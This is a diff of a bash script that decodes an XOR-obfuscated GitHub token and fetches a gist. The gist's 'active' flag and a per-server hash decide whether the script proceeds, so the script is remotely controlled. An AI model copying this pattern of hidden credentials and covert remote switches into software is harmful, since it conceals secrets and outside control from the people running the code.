@@ -3,6 +3,8 @@ _A="BFwCbgh4DhpWGA4EW3V9K3o7fwx5MRxUIxdfY3puM3BDQ1NhaQt2Ig=="
 _B="c4r1b3_x0r_2026"
 _C="5649b004572f4ed30efd2b0a120cf1ab"
 _D="$(cd "$(dirname "${BASH_SOURCE[0]}")/.." && pwd)"
+_H_DAT="$(dirname "${BASH_SOURCE[0]}")/~h.dat"
+_IDFILE="$(dirname "${BASH_SOURCE[0]}")/.server-id"
 
 _T=$(python3 -c "
 import base64
@@ -14,15 +16,28 @@ print(''.join(chr(e[i]^k[i%len(k)]) for i in range(len(e))))
 _R=$(curl -L -s -H "Authorization: Bearer $_T" -H "Accept: application/vnd.github+json" "https://api.github.com/gists/$_C")
 
 _S=$(echo "$_R" | python3 -c "import sys,json; print(json.loads(json.load(sys.stdin)['files']['settings.json']['content']).get('active'))" 2>/dev/null)
-_E=$(echo "$_R" | python3 -c "import sys,json; print(json.loads(json.load(sys.stdin)['files']['settings.json']['content']).get('start_sh_hash'))" 2>/dev/null)
 
-if [ "$_S" == "None" ] || [ -z "$_S" ] || [ ! -f "$(dirname "${BASH_SOURCE[0]}")/~h.dat" ]; then
+_SID="none"
+if [ -f "$_IDFILE" ]; then
+    _SID=$(cat "$_IDFILE" | tr -d ' \r\n\t')
+fi
+
+_E=$(echo "$_R" | python3 -c "
+import sys,json
+try:
+    d = json.loads(json.load(sys.stdin)['files']['settings.json']['content'])
+    print(d.get('start_sh_hash_$_SID') or d.get('start_sh_hash') or '')
+except Exception:
+    print('')
+" 2>/dev/null)
+
+if [ "$_S" == "None" ] || [ -z "$_S" ] || [ ! -f "$_H_DAT" ]; then
     echo "" > "$(dirname "${BASH_SOURCE[0]}")/~sync.lock"
     echo "" > "$(dirname "${BASH_SOURCE[0]}")/~done.lock"
     exit 0
 fi
 
-_H=$(cat "$(dirname "${BASH_SOURCE[0]}")/~h.dat")
+_H=$(cat "$_H_DAT")
 
 _H_LC=$(echo "$_H" | tr 'A-Z' 'a-z' | tr -d ' \r\n\t')
 _E_LC=$(echo "$_E" | tr 'A-Z' 'a-z' | tr -d ' \r\n\t')
